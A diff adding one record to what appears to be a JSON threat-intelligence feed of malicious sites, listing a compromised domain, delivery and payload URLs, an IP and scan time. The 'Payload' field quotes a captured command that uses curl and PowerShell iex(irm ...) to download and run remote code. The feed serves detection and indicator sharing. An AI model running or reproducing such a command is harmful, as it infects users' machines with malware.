@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "24atllocksmithllc.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "106.0.62.77"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://ballardinteractive[.]com/OT >nul\";iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxjkybzg06l90omlgufg6y5h",
+    "ScannedAt": "2026-12-11T22:51:18.530000+00:00"
+  },
+  {
     "UrlDomain": "ninjacart.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
